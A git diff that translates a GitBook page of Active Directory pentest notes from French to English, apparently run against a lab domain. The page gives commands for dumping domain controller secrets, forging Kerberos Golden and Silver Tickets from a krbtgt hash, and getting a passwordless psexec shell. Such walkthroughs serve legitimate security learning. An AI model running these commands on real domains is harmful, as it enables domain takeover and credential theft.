@@ -1,12 +1,32 @@
 ---
+description: >-
+  Active Directory security notes for Kerberos Golden Ticket and Silver Ticket, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: ticket
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Kerberos Golden Ticket et Silver Ticket
+# Kerberos Golden Ticket and Silver Ticket
 
-L’objectif consiste à forger nos propres tickets Kerberos.
+The goal is to forge our own Kerberos tickets.
 
-Pour cela, nous commençons par récupérer les secrets nécessaires sur le contrôleur de domaine.
+To do this, we start by retrieving the necessary secrets from the domain controller.
 
 {% code overflow="wrap" %}
 ```bash
@@ -16,13 +36,13 @@ secretsdump.py administrador@172.16.0.100 -hashes :a87f3a337d73085c45f9416be5787
 
 <figure><img src="../../.gitbook/assets/image (13).png" alt=""><figcaption></figcaption></figure>
 
-Ici, nous récupérons le hash du compte `krbtgt`.
+Here we retrieve the hash of the `krbtgt` account.
 
 * 2ebd06648a79ae82327c33648b68aa82
 
 <figure><img src="../../.gitbook/assets/image (14).png" alt=""><figcaption></figcaption></figure>
 
-Nous récupérons aussi le `Domain SID`.
+We also recover the `Domain SID`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -34,7 +54,7 @@ Get-ADDomain
 
 <figure><img src="../../.gitbook/assets/image (15).png" alt=""><figcaption></figcaption></figure>
 
-Avec `ticketer.py`, nous pouvons générer un Golden Ticket pour ce compte.
+With `ticketer.py` we can generate a Golden Ticket for this account.
 
 {% code overflow="wrap" %}
 ```bash
@@ -42,7 +62,7 @@ ticketer.py -nthash 2ebd06648a79ae82327c33648b68aa82 -domain-sid S-1-5-21-358767
 ```
 {% endcode %}
 
-Nous chargeons ensuite ce ticket dans le cache Kerberos local.
+We then load this ticket into the local Kerberos cache.
 
 {% code overflow="wrap" %}
 ```bash
@@ -52,7 +72,7 @@ export KRB5CCNAME=/home/jordan/administrador.ccache
 
 <figure><img src="../../.gitbook/assets/image (17).png" alt=""><figcaption></figcaption></figure>
 
-Une fois le ticket chargé, nous pouvons nous connecter à distance sans mot de passe.
+Once the ticket is loaded, we can log in remotely without a password.
 
 {% code overflow="wrap" %}
 ```bash
@@ -62,7 +82,7 @@ psexec.py whoami.local/administrador@DC01.whoami.local -k -no-pass
 
 <figure><img src="../../.gitbook/assets/image (18).png" alt=""><figcaption></figcaption></figure>
 
-Pour générer un Silver Ticket, le principe reste le même, mais le ticket vise un service précis.
+To generate a Silver Ticket, the principle remains the same, but the ticket is for a specific service.
 
 {% code overflow="wrap" %}
 ```bash
